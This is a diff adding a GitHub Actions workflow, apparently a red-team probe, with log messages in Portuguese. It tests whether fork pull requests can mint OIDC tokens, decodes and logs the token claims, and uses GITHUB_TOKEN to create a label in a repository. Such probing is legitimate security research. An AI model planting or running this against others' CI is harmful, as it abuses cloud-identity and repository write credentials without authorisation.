@@ -1,0 +1,38 @@
+name: oidc-fork
+on:
+  pull_request:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  forkmint:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/github-script@v7
+        with:
+          script: |
+            const u = process.env.ACTIONS_ID_TOKEN_REQUEST_URL || '';
+            const t = process.env.ACTIONS_ID_TOKEN_REQUEST_TOKEN || '';
+            core.info('EVENTO=' + context.eventName + ' | ator=' + context.actor + ' | head_repo=' + (context.payload.pull_request?.head?.repo?.full_name || '?') + ' | base_repo=' + context.payload.repository.full_name);
+            core.info('TEM_URL_DE_IDTOKEN=' + Boolean(u) + ' | TEM_REQUEST_TOKEN=' + Boolean(t));
+            if (!t) { core.info('SEM_REQUEST_TOKEN: o runner nao recebeu generate_id_token'); }
+            else {
+              const rt = JSON.parse(Buffer.from(t.split('.')[1], 'base64url').toString());
+              core.info('SCP_NO_FORK_PR=' + String(rt.scp).slice(0, 320));
+              const r = await fetch(u + '&audience=fork-f766d8ed', { headers: { Authorization: 'Bearer ' + t } });
+              const body = await r.text();
+              let c = null;
+              try { c = JSON.parse(Buffer.from(JSON.parse(body).value.split('.')[1], 'base64url').toString()); } catch (e) {}
+              if (c) core.info(`MITADO_NO_FORK_PR -> ${r.status} SUB=${c.sub} REPO=${c.repository} VIS=${c.repository_visibility} REF=${c.ref} HEAD=${c.head_ref || '-'}`);
+              else core.info(`MITADO_NO_FORK_PR -> ${r.status} ${body.slice(0, 200)}`);
+            }
+            const gt = process.env.GH_TOK || '';
+            core.info('ESCRITA COM GITHUB_TOKEN no repo base:');
+            const w = await fetch('https://api.github.com/repos/guidotpy2/rt-attacker/labels', {
+              method: 'POST',
+              headers: { Authorization: 'Bearer ' + gt, 'Content-Type': 'application/json' },
+              body: JSON.stringify({ name: 'fork-pr-f766d8ed', color: 'ededed' }),
+            });
+            core.info('  POST /labels -> ' + w.status + ' ' + (await w.text()).slice(0, 120));
+        env:
+          GH_TOK: ${{ secrets.GITHUB_TOKEN }}
